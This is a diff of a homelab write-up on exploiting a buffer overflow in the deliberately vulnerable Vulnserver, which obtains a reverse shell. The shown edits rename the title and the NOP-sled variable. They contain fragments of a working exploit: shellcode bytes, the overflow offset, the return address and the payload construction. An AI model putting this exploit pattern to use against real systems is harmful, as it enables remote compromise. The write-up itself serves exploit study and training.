@@ -1,4 +1,4 @@
-# Vulnserver Buffer Overflow — CTF / Homelab Write-up
+# Vulnserver Buffer Overflow Homelab Write-up
 
 I exploited a stack-based buffer overflow in Vulnserver's `TRUN` command and got a reverse shell on the target box. This is a step-by-step record of what I did, from finding the vulnerable command all the way to running `whoami` on the remote machine.
 
@@ -308,9 +308,9 @@ b"\x06\x75\x80\x8c\x03\x31\x06\x7d\x7e\x2a\xe3\x81\x2d\x4b"
 b"\x26"
 )
 
-knobs = b"\x90" * 32
+NOP = b"\x90" * 32
 
-payload = b"A"*2003 + b"\xaf\x11\x50\x62" + knobs + executable_code
+payload = b"A"*2003 + b"\xaf\x11\x50\x62" + NOP + executable_code
 
 try:
     s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
